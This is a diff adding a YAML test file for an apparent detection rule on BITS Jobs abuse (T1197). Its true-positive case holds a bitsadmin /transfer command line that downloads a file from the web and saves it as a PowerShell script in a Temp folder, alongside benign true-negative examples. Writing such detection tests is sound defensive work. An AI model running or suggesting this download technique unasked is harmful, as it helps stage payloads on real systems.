@@ -1,0 +1,14 @@
+true_positives:
+  - description: Atomic Red Team T1197 (OTRF dataset command line)
+    event:
+      Image: C:\Windows\System32\bitsadmin.exe
+      CommandLine: bitsadmin.exe  /transfer /Download /priority Foreground https://raw.githubusercontent.com/redcanaryco/atomic-red-team/master/atomics/T1197/T1197.md C:\Users\wardog\AppData\Local\Temp\bitsadmin1_flag.ps1
+true_negatives:
+  - description: Listing BITS jobs
+    event:
+      Image: C:\Windows\System32\bitsadmin.exe
+      CommandLine: bitsadmin.exe /list /allusers /verbose
+  - description: Transfer between local paths only
+    event:
+      Image: C:\Windows\System32\bitsadmin.exe
+      CommandLine: bitsadmin.exe /transfer job1 \\fileserver\share\a.msi C:\Temp\a.msi
